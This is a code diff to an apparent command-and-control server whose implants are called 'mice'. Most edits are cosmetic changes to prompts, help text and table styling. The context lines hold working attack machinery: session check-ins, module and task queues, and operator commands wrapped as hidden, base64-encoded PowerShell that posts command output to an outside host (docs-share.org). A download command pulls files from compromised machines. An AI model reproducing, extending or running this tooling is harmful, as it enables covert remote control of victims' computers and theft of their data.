@@ -40,7 +40,7 @@ RESULTS_PATH = '///results'
 UPLOAD_PATH = '/post/data/upload'
 INDEX_FILE = 'index.html'
 MODULES_DIR = 'modules'
-PROMPT_TEXT = "mouse ► "
+PROMPT_TEXT = "trap ► "
 PROMPT_STYLE = "grey50"
 MODULES = {}
 
@@ -102,7 +102,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 session = Session(SESSION_COUNTER, client_ip)
                 SESSIONS[SESSION_COUNTER] = session
                 SESSION_COUNTER += 1
-                log(f"[sky_blue2][♥︎] Session from {client_ip}\n[/sky_blue2]")
+                log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ NEW: [/grey58][sky_blue2]{client_ip}\n[/sky_blue2]")
             
             session.checkin()
 
@@ -239,7 +239,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
-COMMANDS = ['sessions', 'use', 'back', 'mode', 'modules', 'task', 'download', 'help', 'q']
+COMMANDS = ['mice', 'sessions', 'use', 'back', 'mode', 'modules', 'task', 'download', 'help', 'q']
 
 class MouseLexer(Lexer):
     def lex_document(self, document):
@@ -291,9 +291,9 @@ def command_input_thread():
                 os._exit(0)
 
             elif base_cmd == 'help':
-                console.print("[grey74]  sessions          - list sessions[/]")
-                console.print("[grey74]  use <id>          - select session[/]")
-                console.print("[grey74]  back              - deselect session[/]")
+                console.print("[grey74]  mice              - list mice[/]")
+                console.print("[grey74]  use <id>          - select mouse[/]")
+                console.print("[grey74]  back              - deselect mouse[/]")
                 console.print("[grey74]  mode (raw/ps)     - get/set command mode[/]")
                 console.print("[grey74]  modules           - list available modules[/]")
                 console.print("[grey74]  task <file>       - queue a .bin file by path[/]")
@@ -304,8 +304,8 @@ def command_input_thread():
                 console.print("[grey74]  q                 - quit[/]")
                 continue
 
-            elif base_cmd == 'sessions':
-                table = Table()
+            elif base_cmd == 'mice' or base_cmd == 'sessions':
+                table = Table(border_style="grey35", header_style="grey50")
                 table.add_column("ID", style="red3", justify="center")
                 table.add_column("IP Address", style="grey58")
                 table.add_column("Last Checkin", style="sky_blue2")
@@ -322,7 +322,8 @@ def command_input_thread():
                         target_id = int(parts[1])
                         if target_id in SESSIONS:
                             CURRENT_SESSION_ID = target_id
-                            PROMPT_TEXT = f"𓊆{target_id}𓊇 TRAP ► "
+                            PROMPT_TEXT = f"𓊆{target_id}𓊇 MOUSE ► "
+                            console.print(f"[grey58]\n ╰› {target_id}\n[/grey58]")
                         else:
                             console.print("[-] Invalid session ID", style="red")
                     except ValueError:
@@ -333,7 +334,7 @@ def command_input_thread():
 
             elif base_cmd == 'back':
                 CURRENT_SESSION_ID = None
-                PROMPT_TEXT = "mouse ► "
+                PROMPT_TEXT = "trap ► "
                 continue
 
             elif base_cmd == 'modules':
@@ -342,7 +343,7 @@ def command_input_thread():
                 if not MODULES:
                     console.print("[-] No modules found in modules/", style="red")
                 else:
-                    table = Table()
+                    table = Table(border_style="grey35", header_style="grey50")
                     table.add_column("Module", style="sky_blue2")
                     table.add_column("File", style="grey74")
                     table.add_column("Size", style="plum3", justify="right")
@@ -377,20 +378,20 @@ def command_input_thread():
             if base_cmd in MODULES:
                 mod_path = MODULES[base_cmd]
                 session.task_queue.append(mod_path)
-                console.print(f"[⊹] Queued module: {base_cmd}", style="grey50")
+                console.print(f"[𝒊] Queued module: {base_cmd}", style="grey50")
                 continue
 
             if base_cmd in PRESETS:
                 preset_cmd = PRESETS[base_cmd]
                 session.cmd_queue.append(preset_cmd)
-                console.print(f"[⊹] Queued: {base_cmd}", style="grey50")
+                console.print(f"[𝒊] Queued: {base_cmd}", style="grey50")
                 continue
 
             if base_cmd == 'task':
                 if len(cmd) > 5:
                     task_file = cmd[5:].strip()
                     session.task_queue.append(task_file)
-                    console.print(f"[⊹] Queued task: {task_file}", style="grey50")
+                    console.print(f"[𝒊] Queued task: {task_file}", style="grey50")
                 else:
                     console.print("[-] Usage: task <filename>", style="red")
 
@@ -409,20 +410,20 @@ def command_input_thread():
                     encoded_cmd = base64.b64encode(raw_ps.encode('utf-16le')).decode('utf-8')
                     ps_cmd = f'powershell -nop -w hidden -enc {encoded_cmd}'
                     session.cmd_queue.append(ps_cmd)
-                    console.print(f"[⊹] Queued download: {remote_path}", style="sky_blue2")
+                    console.print(f"[𝒊] Queued download: {remote_path}", style="sky_blue2")
                 else:
                     console.print("[-] Usage: download <remote_path>", style="red")
 
             else:
                 if session.mode == 'raw':
                     session.cmd_queue.append(cmd)
-                    console.print(f"[⊹] Queued: {cmd}", style="sky_blue2")
+                    console.print(f"[𝒊] Queued: {cmd}", style="sky_blue2")
                 else:
                     raw_ps = f'[System.Net.ServicePointManager]::Expect100Continue = $false; $o=({cmd} *>&1 | Out-String); if ([string]::IsNullOrEmpty($o)) {{ $o = " " }}; $b=[System.Text.Encoding]::UTF8.GetBytes($o); iwr https://docs-share.org///results -UseBasicParsing -Method POST -Body $b'
                     encoded_cmd = base64.b64encode(raw_ps.encode('utf-16le')).decode('utf-8')
                     ps_cmd = f'powershell -nop -w hidden -enc {encoded_cmd}'
                     session.cmd_queue.append(ps_cmd)
-                    console.print(f"[⊹] Queued: {cmd}", style="sky_blue2")
+                    console.print(f"[𝒊] Queued: {cmd}", style="sky_blue2")
 
         except EOFError:
             break
@@ -461,12 +462,12 @@ def run():
     if os.path.exists(CERT_FILE) and os.path.exists(KEY_FILE):
         context = _make_ssl_context(CERT_FILE, KEY_FILE)
         httpd.socket = context.wrap_socket(httpd.socket, server_side=True)
-        console.print("="*36, style="grey42")
+        console.print("═══════"*8, style="grey42")
         console.print(banner, style="red3")
-        console.print("="*36, style="grey42")
-        console.print(f"[*] Listening on https://{HOST}:{PORT}", style="grey42")
-        console.print("[*] Mice will beacon every 10s", style="grey42")
-        console.print("="*36, style="grey42")
+        console.print("═══════"*8, style="grey42")
+        console.print(f"[𝒊] Listening on https://{HOST}:{PORT}", style="grey42")
+        console.print("[𝒊] Mice will beacon every 10s", style="grey42")
+        console.print("═══════"*8, style="grey42")
         sys.stdout.flush()
     else:
         print(f"[!] SSL Certs not found ({CERT_FILE}, {KEY_FILE}). Generating self-signed...")
